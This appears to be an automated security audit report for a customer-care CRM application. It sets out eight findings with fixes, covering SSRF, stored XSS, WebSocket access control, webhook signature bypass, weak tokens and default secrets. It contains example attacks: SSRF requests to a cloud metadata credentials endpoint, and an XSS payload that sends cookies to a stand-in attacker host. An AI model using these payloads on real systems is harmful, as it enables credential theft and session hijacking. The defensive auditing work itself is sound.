@@ -1,0 +1,286 @@
+# Security Audit Report — Tong Tji Customer Care CRM (`tta-crm`)
+
+**Audit Date:** October 30, 2026  
+**Auditor:** Automated Deep Security Analysis  
+**Application:** Tong Tji Customer Care CRM (`tta-crm`)  
+**Scope:** Source Code, Authentication, Authorization (RBAC), WebSockets, Webhooks, Object Storage, API Endpoints, and Session Management.
+
+---
+
+## 1. Executive Summary & Risk Matrix
+
+A comprehensive static and architectural security audit was conducted across the `tta-crm` repository. The application exhibits commendable defense-in-depth foundations in several areas:
+* Use of **parameterized Prisma ORM queries** preventing SQL Injection.
+* **Timing-safe cryptographic comparisons** (`crypto.timingSafeEqual`) for password and token checks.
+* **Strict RFC 4515 LDAP escaping** preventing LDAP Injection.
+* **Server-side authorization guards** on Server Actions and Route Handlers.
+
+However, several critical and high-severity security vulnerabilities were identified in the media handling, chat rendering, WebSocket gateway, and external webhook integrations. These require immediate remediation before scaling in a production environment.
+
+### Vulnerability Summary Table
+
+| Finding ID | Severity | Category | Vulnerability Summary | Location |
+|---|---|---|---|---|
+| **SEC-01** | 🔴 **CRITICAL** | SSRF | Unrestricted Server-Side Request Forgery on Media Preview Route | [`app/api/conversations/media/preview/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts#L85-L100) |
+| **SEC-02** | 🔴 **CRITICAL** | Stored XSS | Raw Unsanitized HTML Rendering in Chat Streams via `dangerouslySetInnerHTML` | [`src/modules/conversations/components/ChatMessageItem.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx#L317) & [`CustomerChatView.tsx`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx#L677) |
+| **SEC-03** | 🟠 **HIGH** | Broken Access Control | Unauthenticated WebSocket Topic Subscription on `/ws` | [`server.mjs`](file:///d:/TongTji/Project/tta-crm/server.mjs#L110-L156) |
+| **SEC-04** | 🟠 **HIGH** | Authentication Bypass | Webhook Signature Verification Bypass for HOME and Unconditional Fallback for Qontak | [`app/api/webhooks/home/route.ts`](file:///d:/TongTji/Project/tta-crm/app/api/webhooks/home/route.ts#L12-L21) & [`webhook.service.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/webhook/services/webhook.service.ts#L223-L227) |
+| **SEC-05** | 🟡 **MEDIUM** | Cryptographic Weakness | Low Entropy (40-bit / 10-hex chars) on Customer Session Tokens | [`conversation.repository.ts`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/repositories/conversation.repository.ts#L64) |
+| **SEC-06** | 🟡 **MEDIUM** | Insecure Defaults | Hardcoded Fallback Secrets for `SESSION_SECRET` in Production | [`src/lib/env.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/env.ts#L10) & [`src/lib/auth.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/auth.ts#L10) |
+| **SEC-07** | 🟡 **MEDIUM** | TLS Verification | Disabled TLS Certificate Verification (`rejectUnauthorized: false`) in LDAP Client | [`src/lib/ldap.ts`](file:///d:/TongTji/Project/tta-crm/src/lib/ldap.ts#L84-L109) |
+| **SEC-08** | 🔵 **LOW / INFO** | Rate Limiting | Missing Rate Limiting on Login, Webhook, and File Upload Endpoints | Global (`app/api/*`, `authService`) |
+
+---
+
+## 2. Detailed Findings & Remediation
+
+### 🔴 SEC-01: Unrestricted Server-Side Request Forgery (SSRF) in Media Preview
+
+* **Vulnerability Type:** Server-Side Request Forgery (CWE-918)
+* **Affected File:** [`app/api/conversations/media/preview/route.ts#L85-L101`](file:///d:/TongTji/Project/tta-crm/app/api/conversations/media/preview/route.ts#L85-L101)
+* **Mechanics:**
+  The `GET /api/conversations/media/preview` route accepts a `url` query parameter without requiring user authentication. If provided, the server executes an unconstrained `fetch(urlParam)` and streams the raw upstream response back to the client:
+  ```typescript
+  // app/api/conversations/media/preview/route.ts
+  if (urlParam) {
+    const upstream = await fetch(urlParam);
+    if (!upstream.ok) {
+      return new NextResponse("Failed to load file", { status: upstream.status });
+    }
+    // ...
+    return new Response(upstream.body, { status: 200, headers });
+  }
+  ```
+* **Attack Scenario:**
+  An unauthenticated remote attacker can query internal endpoints and cloud metadata services:
+  ```http
+  GET /api/conversations/media/preview?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1
+  GET /api/conversations/media/preview?url=http://127.0.0.1:6379/ HTTP/1.1
+  ```
+  This allows exfiltration of AWS IAM instance credentials, internal Redis data, and private intranet resources.
+* **Remediation:**
+  1. Remove the arbitrary external `fetch(urlParam)` fallback entirely.
+  2. Restrict previewing strictly to validated S3 keys stored within the internal private bucket via `storageAdapter.getObject(targetKey)`.
+  3. Enforce that `targetKey` starts with allowed paths (e.g. `conversations/`) and reject path traversal attempts (`..`).
+  4. Require an active session or a valid customer room token before serving media files.
+
+---
+
+### 🔴 SEC-02: Stored Cross-Site Scripting (XSS) in Chat Streams
+
+* **Vulnerability Type:** Stored Cross-Site Scripting (CWE-79)
+* **Affected Files:**
+  * [`src/modules/conversations/components/ChatMessageItem.tsx#L310-L318`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/ChatMessageItem.tsx#L310-L318)
+  * [`src/modules/conversations/components/CustomerChatView.tsx#L674-L678`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/components/CustomerChatView.tsx#L674-L678)
+* **Mechanics:**
+  When a message contains HTML-like syntax (`/<\/?[a-z][\s\S]*>/i.test(message.content)`), the application renders it directly to the DOM using `dangerouslySetInnerHTML`:
+  ```tsx
+  <div
+    className="tiptap-content ..."
+    dangerouslySetInnerHTML={{ __html: message.content }}
+  />
+  ```
+  Neither the backend database write nor the frontend renderer executes any HTML sanitization.
+* **Attack Scenario:**
+  A customer or an attacker communicating via the public web-chat link can send a message containing an active XSS vector:
+  ```html
+  <img src="x" onerror="fetch('https://attacker.site/log?c=' + document.cookie)">
+  ```
+  When the customer care agent opens the Live Chat workspace, the script runs in the agent's browser, enabling session hijacking, CSRF actions as the agent, or exfiltration of sensitive customer data and ticket information.
+* **Remediation:**
+  1. Install a DOM sanitization library such as `dompurify` (and `@types/dompurify`):
+     ```bash
+     pnpm add dompurify && pnpm add -D @types/dompurify
+     ```
+  2. Sanitize all HTML strings prior to injection into the DOM:
+     ```tsx
+     import DOMPurify from "dompurify";
+
+     <div
+       className="tiptap-content ..."
+       dangerouslySetInnerHTML={{ __html: DOMPurify.sanitize(message.content) }}
+     />
+     ```
+  3. Alternatively, parse and render rich text via Tiptap's read-only React component or Markdown parser rather than accepting raw HTML strings.
+
+---
+
+### 🟠 SEC-03: Broken Access Control on WebSocket Subscriptions
+
+* **Vulnerability Type:** Broken Object Level Authorization (CWE-285, CWE-862)
+* **Affected File:** [`server.mjs#L110-L156`](file:///d:/TongTji/Project/tta-crm/server.mjs#L110-L156)
+* **Mechanics:**
+  1. When a client upgrades to `/ws`, if the JWT verification fails or no token is provided, the server catches the error and still proceeds with the connection upgrade (`ws.user = null`).
+  2. In the `message` event handler:
+     ```javascript
+     if (action === 'subscribe' && targetScope) {
+       addToScope(targetScope, ws);
+       ws.send(JSON.stringify({ type: 'subscribed', scope: targetScope }));
+     }
+     ```
+     Any connected socket—including anonymous/unauthenticated ones—can subscribe to any scope (such as `conversations:list`, `session:<sessionId>`, or `ticket:<ticketId>`).
+* **Attack Scenario:**
+  An unauthorized external actor can open a WebSocket connection to `wss://crm.tongtji.com/ws` and send:
+  ```json
+  { "action": "subscribe", "scope": "conversations:list" }
+  ```
+  The server adds the connection and streams confidential customer messages, live chat updates, and agent status broadcasts directly to the attacker.
+* **Remediation:**
+  1. Deny WebSocket upgrade requests that lack a valid authenticated agent JWT or customer room token.
+  2. Enforce scope authorization before executing `addToScope`:
+     * Global scopes (`conversations:list`, `tickets:list`, `dashboard:metrics`) must require an authenticated agent session (`ws.user != null`).
+     * Session-specific scopes (`session:<id>`) must require either an agent session or a customer whose room token matches the requested session.
+
+---
+
+### 🟠 SEC-04: Signature Verification Bypass on External Webhooks
+
+* **Vulnerability Type:** Authentication Bypass (CWE-287)
+* **Affected Files:**
+  * [`app/api/webhooks/home/route.ts#L12-L21`](file:///d:/TongTji/Project/tta-crm/app/api/webhooks/home/route.ts#L12-L21)
+  * [`src/modules/webhook/services/webhook.service.ts#L223-L227`](file:///d:/TongTji/Project/tta-crm/src/modules/webhook/services/webhook.service.ts#L223-L227)
+* **Mechanics:**
+  * **HOME Work Order Webhook:**
+    ```typescript
+    const webhookSecret = process.env.HOME_WEBHOOK_SECRET;
+    if (webhookSecret && signature) {
+      const isValid = verifyHomeWebhookSignature(rawBody, signature, webhookSecret);
+      if (!isValid) return NextResponse.json({ error: "Invalid webhook signature" }, { status: 401 });
+    }
+    ```
+    If an attacker sends a POST request with **no signature header** (`x-home-signature` omitted), `signature` is falsy, causing the entire `if` block to be skipped. The forged payload is processed without verification!
+  * **Qontak Webhook:**
+    ```typescript
+    const expected = (env.QONTAK_WEBHOOK_TOKEN || "").trim();
+    if (!expected) {
+      return true; // Allows unauthenticated requests if token is omitted from env
+    }
+    ```
+* **Attack Scenario:**
+  An attacker can spoof status updates for HOME Work Orders to mark tickets as `Resolved` or `Closed`, or trigger automated opening replies by hitting `/api/webhooks/home` with no signature headers.
+* **Remediation:**
+  1. In `app/api/webhooks/home/route.ts`, enforce signature presence unconditionally:
+     ```typescript
+     const webhookSecret = process.env.HOME_WEBHOOK_SECRET;
+     if (!webhookSecret) {
+       return NextResponse.json({ error: "Server webhook configuration error" }, { status: 500 });
+     }
+     if (!signature || !verifyHomeWebhookSignature(rawBody, signature, webhookSecret)) {
+       return NextResponse.json({ error: "Invalid or missing webhook signature" }, { status: 401 });
+     }
+     ```
+  2. For Qontak, require `QONTAK_WEBHOOK_TOKEN` in production environments and fail closed if not set.
+
+---
+
+### 🟡 SEC-05: Low Entropy on Customer Web-Chat Session Tokens
+
+* **Vulnerability Type:** Insecure Randomness & Token Enumeration (CWE-330)
+* **Affected File:** [`src/modules/conversations/repositories/conversation.repository.ts#L64`](file:///d:/TongTji/Project/tta-crm/src/modules/conversations/repositories/conversation.repository.ts#L64)
+* **Mechanics:**
+  Customer room access tokens are generated as 5 random bytes:
+  ```typescript
+  let sessionToken = crypto.randomBytes(5).toString("hex"); // 10 hex characters
+  ```
+  $16^{10} = 2^{40} \approx 1.09 \times 10^{12}$ combinations. Because these tokens do not expire and serve as the sole bearer credential for customer conversation history, complaints, and ticket data, 40 bits of entropy is below modern security standards (minimum 128 bits).
+* **Remediation:**
+  Increase the token entropy to 16 or 32 random bytes (128-bit to 256-bit entropy):
+  ```typescript
+  let sessionToken = crypto.randomBytes(16).toString("hex"); // 32 characters
+  ```
+
+---
+
+### 🟡 SEC-06: Insecure Default Fallback for `SESSION_SECRET`
+
+* **Vulnerability Type:** Hardcoded Cryptographic Key (CWE-798)
+* **Affected Files:**
+  * [`src/lib/env.ts#L10`](file:///d:/TongTji/Project/tta-crm/src/lib/env.ts#L10)
+  * [`src/lib/auth.ts#L10`](file:///d:/TongTji/Project/tta-crm/src/lib/auth.ts#L10)
+  * [`server.mjs#L17`](file:///d:/TongTji/Project/tta-crm/server.mjs#L17)
+* **Mechanics:**
+  If `SESSION_SECRET` is unset or blank, the system falls back to a public static string:
+  `"dev-session-secret-change-in-production"` or `"tta-crm-super-secret-default-key-32chars"`.
+* **Attack Scenario:**
+  If a deployment misconfigures `.env`, an attacker can forge valid HS256 JWT tokens containing `userId: 1` and `role: "super_admin"`, obtaining complete administrative takeover.
+* **Remediation:**
+  Update `src/lib/env.ts` with strict Zod validation:
+  ```typescript
+  SESSION_SECRET: z.string().min(32).refine(
+    (val) => process.env.NODE_ENV !== "production" || val !== "dev-session-secret-change-in-production",
+    { message: "SESSION_SECRET must be securely generated and cannot use default value in production." }
+  )
+  ```
+
+---
+
+### 🟡 SEC-07: Disabled TLS Certificate Validation in LDAP Client
+
+* **Vulnerability Type:** Improper Certificate Validation (CWE-295)
+* **Affected File:** [`src/lib/ldap.ts#L84, L109`](file:///d:/TongTji/Project/tta-crm/src/lib/ldap.ts#L84)
+* **Mechanics:**
+  The LDAP client options hardcode `rejectUnauthorized: false` for LDAPS and `startTLS`:
+  ```typescript
+  if (connectionConfig.useSsl) {
+    clientOptions.tlsOptions = {
+      rejectUnauthorized: false,
+    };
+  }
+  ```
+* **Attack Scenario:**
+  On a corporate local area network (LAN), an attacker performing ARP spoofing or rogue gateway attacks can intercept the TLS connection and harvest user credentials in plaintext during LDAP bind operations.
+* **Remediation:**
+  Set `rejectUnauthorized: true` by default in production, allowing administrators to optionally provide custom CA certificates (`ca` option) for internal corporate Active Directory certification authorities.
+
+---
+
+### 🔵 SEC-08: Absence of Rate Limiting on Public Endpoints
+
+* **Vulnerability Type:** Uncontrolled Resource Consumption (CWE-400 / CWE-799)
+* **Affected Endpoints:**
+  * Agent Login: `/login` (via `authService.authenticate`)
+  * Web-chat entry: `/c/[token]`
+  * Media upload: `/api/conversations/upload`
+* **Mechanics:**
+  The application currently has no IP-based or account-based rate limiter.
+* **Attack Scenario:**
+  * Password brute-forcing against the `admin` account.
+  * Distributed DoS or storage exhaustion by repeatedly uploading 10MB files to the private S3 bucket.
+* **Remediation:**
+  Integrate Redis-based rate limiting (e.g. using `ioredis` sliding window or token bucket algorithm) on public-facing endpoints.
+
+---
+
+## 3. Positive Security Controls (*Codebase Strengths*)
+
+1. **SQL Injection Resistance:** No raw query methods (`$queryRawUnsafe`) are utilized in business logic. All database persistence goes through Prisma ORM using safe parameterized queries.
+2. **RFC 4515 LDAP Injection Prevention:** User inputs passed into LDAP search filters are sanitized through `escapeLdapFilter()`, neutralizing characters such as `*`, `(`, `)`, `\`, and null bytes.
+3. **Robust Password Hashing:** Node.js native `crypto.scrypt` with random 16-byte salts and `crypto.timingSafeEqual` prevents timing side-channel attacks during authentication.
+4. **Server-Side Authorization Boundary:** Every Server Action explicitly validates `hasPermission(session.userId, ...)` on the server prior to performing mutations.
+
+---
+
+## 4. Remediation Roadmap
+
+```mermaid
+flowchart TD
+    subgraph Phase1["Phase 1: Immediate Hotfixes (Day 1)"]
+        F1["SEC-01: Remove SSRF fallback in media/preview"]
+        F2["SEC-02: Sanitize HTML chat messages with DOMPurify"]
+        F3["SEC-04: Fix signature check bypass in HOME webhook"]
+    end
+
+    subgraph Phase2["Phase 2: Authentication & Transport (Day 2-3)"]
+        F4["SEC-03: Scope authorization in WebSocket server.mjs"]
+        F5["SEC-05: Increase sessionToken entropy to 16 bytes"]
+        F6["SEC-06: Strict production enforcement for SESSION_SECRET"]
+    end
+
+    subgraph Phase3["Phase 3: Hardening & Infrastructure (Week 1)"]
+        F7["SEC-07: Enable TLS verification in LDAP"]
+        F8["SEC-08: Add Redis rate limiting for auth & upload endpoints"]
+    end
+
+    Phase1 --> Phase2 --> Phase3
+```
+
